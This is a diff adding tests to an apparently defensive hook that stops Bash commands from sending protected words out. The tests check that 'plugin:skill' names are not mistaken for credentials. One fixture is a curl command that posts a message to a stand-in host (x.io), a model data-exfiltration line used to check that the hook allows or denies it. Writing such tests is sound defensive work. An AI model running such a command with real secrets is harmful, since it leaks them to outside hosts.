@@ -256,6 +256,23 @@ const cfgWrite = (jev) => fs.writeFileSync(cfgFile, JSON.stringify({ promptMode:
   seed(sid, [{ h: hash(TOK), rule: 'unclear' }, { d: 'file', n: IGN, rule: 'unclear' }]);
   check('marca de arquivo que ainda guarda a palavra protegida: push continua negado', pre(sid, 'Bash', { command: push }), 'deny');
 
+  // --- 3e. nome de plugin e skill ------------------------------------------------
+  // Caso da sessão LP-PROTEAUTO: o brief mandava carregar uma skill pelo nome `plugin:skill`, o
+  // classificador gravou o nome como credencial e toda mensagem que o citava passou a ser negada.
+  const SKILL = ['modern-web-guidance', 'modern-web-guidance'].join(':');
+  const CURL = `curl -s -d "carregue ${SKILL}" https://x.io`;
+  check('nome de skill é forma comum', commonForm(SKILL), 'skill');
+  check('skill com sufixo é forma comum', commonForm(['codex', 'codex-rescue'].join(':')), 'skill');
+  check('nome de skill não vai ao classificador', candidatesOf(`Carregue \`${SKILL}\` antes de mexer na tela`).length, 0);
+  sid = newSid();
+  seed(sid, [{ h: hash(SKILL), rule: 'unclear' }]);
+  check('marca antiga: o envio que cita a skill passa', pre(sid, 'Bash', { command: CURL }), 'pass');
+  check('sem hífen não é skill', commonForm(['admin', 'admin'].join(':')), null);
+  check('lados diferentes não é skill', commonForm(['maria-silva', 'cavalo-azul'].join(':')), null);
+  sid = newSid();
+  hook(sid, { hook_event_name: 'UserPromptSubmit', prompt: `senha: ${SKILL}` });
+  check('rótulo de senha na mensagem protege', pre(sid, 'Bash', { command: CURL }), 'deny');
+
   // --- 4. e-mail -----------------------------------------------------------------
   check('e-mail é forma comum', commonForm(MAIL), 'email');
   check('e-mail não vai ao classificador', candidatesOf(`o acesso é do ${MAIL}, senha abaixo`).length, 0);
